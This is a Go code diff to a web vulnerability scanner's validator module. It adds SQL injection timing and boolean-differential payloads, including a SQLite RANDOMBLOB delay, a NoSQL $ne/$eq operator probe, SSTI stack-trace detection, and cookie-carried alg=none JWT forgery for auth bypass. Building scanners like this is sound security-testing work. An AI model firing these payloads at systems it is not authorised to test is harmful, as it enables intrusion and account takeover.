@@ -2,6 +2,7 @@ package validators
 
 import (
 	"context"
+	"fmt"
 	"net/http"
 	"net/url"
 	"regexp"
@@ -14,11 +15,18 @@ import (
 var (
 	sqliSleepSeconds    = 5
 	sqliTimingThreshold = 4 * time.Second
-	reSQLiSignature     = regexp.MustCompile(`(?i)(you have an error in your sql syntax|sqlstate\[|pg_query|unclosed quotation mark after the character string|ora-[0-9]{5}|sqlite3::|mysql_fetch|supplied argument is not a valid mysql|postgresql.*error|syntax error at or near|microsoft ole db provider|odbc sql server|sqlite error|db2 sql error)`)
+	reSQLiSignature     = regexp.MustCompile(`(?i)(you have an error in your sql syntax|sqlstate\[|pg_query|unclosed quotation mark after the character string|ora-[0-9]{5}|sql command not properly ended|missing expression|sqlite3::|sqlite3\.operationalerror|unrecognized token|mysql_fetch|supplied argument is not a valid mysql|pymysql\.|psycopg2\.|pq:\s*syntax error|postgresql.*error|syntax error at or near|microsoft ole db provider|odbc sql server|sqlite error|db2 sql error|pdoexception|com\.mysql\.jdbc)`)
+	reVolatileNoise     = regexp.MustCompile(`(?i)\b([0-9]{4}-[0-9]{2}-[0-9]{2}[T ][0-9]{2}:[0-9]{2}:[0-9]{2}(?:\.[0-9]+)?Z?|[0-9a-f]{8}-[0-9a-f]{4}-[0-9a-f]{4}-[0-9a-f]{4}-[0-9a-f]{12}|[0-9a-f]{16,}|[0-9]{5,})\b`)
+	reSSTIStackHint     = regexp.MustCompile(`(?i)(jinja2\.exceptions|templatenotfound|undefinederror|twig\\error|freemarker\.core|thymeleaf|velocityexception|mako\.exceptions|actionview::template::error)`)
 	reTraversalPasswd   = regexp.MustCompile(`root:x:0:0:|daemon:x:1:1:|\[extensions\]|\[boot loader\]|cm9vdDp4OjA6MD`)
 	reMetaRedirect      = regexp.MustCompile(`(?is)<meta[^>]+http-equiv=["']?refresh["']?[^>]+url=([^"'>\s]+)`)
 	reJSRedirect        = regexp.MustCompile(`(?is)(?:window\.location|location\.href|location\.replace)\s*(?:=|\()\s*["']([^"']+)`)
 )
+
+func normalizeBodyForDiff(s string) string {
+	cleaned := reVolatileNoise.ReplaceAllString(s, "#")
+	return strings.Join(strings.Fields(cleaned), " ")
+}
 
 // RunSQLi performs error-based, quoted/unquoted boolean differential, UNION, NoSQL, and multi-DB timing SQLi checks.
 func RunSQLi(ctx context.Context, client *http.Client, targetURL, param, token string, opts ...TargetSpec) *Result {
@@ -100,16 +108,41 @@ func RunSQLi(ctx context.Context, client *http.Client, targetURL, param, token s
 			wafBlockedSQLi = true
 		}
 		if eT == nil && eF == nil {
-			diff := absDiff(len(bTrue), len(bFalse))
-			hit := len(baseBody) > 0 && absDiff(len(bTrue), len(baseBody)) <= 48 && diff >= 48
+			normBase := normalizeBodyForDiff(baseBody)
+			normTrue := normalizeBodyForDiff(bTrue)
+			normFalse := normalizeBodyForDiff(bFalse)
+			rawDiff := absDiff(len(bTrue), len(bFalse))
+			normDiff := absDiff(len(normTrue), len(normFalse))
+			baseClose := absDiff(len(normTrue), len(normBase)) <= 48 || normTrue == normBase
+			hit := len(normBase) > 0 && baseClose && (normDiff >= 32 || (rawDiff >= 48 && absDiff(len(bTrue), len(baseBody)) <= 48)) && normTrue != normFalse
 			probes = append(probes, ProbeResult{
 				Name:     "sqli_boolean_diff",
 				Injected: pair[0] + " vs " + pair[1],
 				Hit:      hit,
-				Detail:   verdictText(hit, "真假布尔条件产生显著确定性响应差异", "真假条件无显著响应差分"),
+				Detail:   verdictText(hit, "真假布尔条件产生显著确定性结构响应差异", "真假条件无显著响应差分"),
 			})
 			if hit {
 				return finalizeResultFlags(joinProbes("sqli", token, probes, "boolean-based differential"), wafBlockedSQLi, rateLimitedSQLi)
+			}
+		}
+	}
+
+	// 2b. Query-syntax NoSQL operator differential ($ne vs $eq) on form/query params
+	if strings.EqualFold(spec.ParamIn, "") || strings.EqualFold(spec.ParamIn, "query") || strings.EqualFold(spec.ParamIn, "form") {
+		stT, bTrue, _, _, eT := doSpecProbe(ctx, client, targetURL, param+"[$ne]", "__artex_miss_"+token, spec)
+		stF, bFalse, _, _, eF := doSpecProbe(ctx, client, targetURL, param+"[$eq]", "__artex_miss_"+token, spec)
+		if stT == http.StatusTooManyRequests || stF == http.StatusTooManyRequests {
+			rateLimitedSQLi = true
+		}
+		if eT == nil && eF == nil && stT >= 200 && stT < 300 {
+			nt, nf := normalizeBodyForDiff(bTrue), normalizeBodyForDiff(bFalse)
+			hit := len(nt) > 0 && nt != nf && (absDiff(len(nt), len(nf)) >= 32 || stT != stF)
+			probes = append(probes, ProbeResult{
+				Name: "nosql_operator_diff", Injected: param + "[$ne] vs [$eq]", Hit: hit,
+				Detail: verdictText(hit, "NoSQL 操作符 ($ne/$eq) 产生确定性查询差分", "NoSQL 操作符无差分"),
+			})
+			if hit {
+				return finalizeResultFlags(joinProbes("sqli", token, probes, "nosql operator differential"), wafBlockedSQLi, rateLimitedSQLi)
 			}
 		}
 	}
@@ -124,6 +157,7 @@ func RunSQLi(ctx context.Context, client *http.Client, targetURL, param, token s
 		"1;WAITFOR DELAY '0:0:" + sec + "'--",
 		"' WAITFOR DELAY '0:0:" + sec + "'--",
 		"' AND 1=DBMS_PIPE.RECEIVE_MESSAGE('a'," + sec + ")--",
+		"' AND 1=LIKE('ABCDEFG',UPPER(HEX(RANDOMBLOB(100000000/2))))--",
 	}
 	for _, inj := range timePayloads {
 		st, _, _, el, err := doSpecProbe(ctx, client, targetURL, param, inj, spec)
@@ -259,11 +293,16 @@ func RunSSTI(ctx context.Context, client *http.Client, targetURL, param, token s
 			wafBlocked = true
 		}
 		hit := (strings.Contains(body, prod) || strings.Contains(body, "9801547") || strings.Contains(body, "7777777")) && !strings.Contains(body, inj)
+		stackHint := !hit && !reSSTIStackHint.MatchString(baseBody) && reSSTIStackHint.MatchString(body)
+		detailMsg := verdictText(hit, "服务端动态计算并回显模板算术求值结果 ("+expr+"="+prod+")", "表达式未被求值")
+		if stackHint {
+			detailMsg = "模板引擎异常堆栈暴露 (" + inj + ")——建议补测语言定制 SSTI Payload"
+		}
 		probes = append(probes, ProbeResult{
 			Name:     "ssti_eval",
 			Injected: inj,
 			Hit:      hit,
-			Detail:   verdictText(hit, "服务端动态计算并回显模板算术求值结果 ("+expr+"="+prod+")", "表达式未被求值"),
+			Detail:   detailMsg,
 		})
 		if hit {
 			return finalizeResultFlags(joinProbes("ssti", token, probes, ""), wafBlocked, rateLimited)
@@ -449,6 +488,23 @@ func RunAuthBypass(ctx context.Context, client *http.Client, targetURL, param, t
 			})
 			if hit {
 				return finalizeResultFlags(joinProbes("auth_bypass", token, probes, nt.label+" accepted"), wafBlockedAuth, rateLimitedAuth)
+			}
+		}
+		// Cookie-carried JWT alg=none forgery
+		rCookie, _ := http.NewRequestWithContext(ctx, method, targetURL, nil)
+		if rCookie != nil {
+			rCookie.Header.Set("Cookie", fmt.Sprintf("token=%s; session=%s; jwt=%s", nt.jwt, nt.jwt, nt.jwt))
+			if respC, errC := client.Do(rCookie); errC == nil {
+				_ = respC.Body.Close()
+				trackAuthStatus(respC.StatusCode)
+				hitC := respC.StatusCode >= 200 && respC.StatusCode < 300
+				probes = append(probes, ProbeResult{
+					Name: nt.label + "_cookie", Injected: "Cookie: jwt=<" + nt.label + ">", Hit: hitC,
+					Detail: verdictText(hitC, "Cookie 携带未签名 JWT 绕过 401/403", "Cookie 未接受未签名 JWT"),
+				})
+				if hitC {
+					return finalizeResultFlags(joinProbes("auth_bypass", token, probes, nt.label+" cookie accepted"), wafBlockedAuth, rateLimitedAuth)
+				}
 			}
 		}
 	}
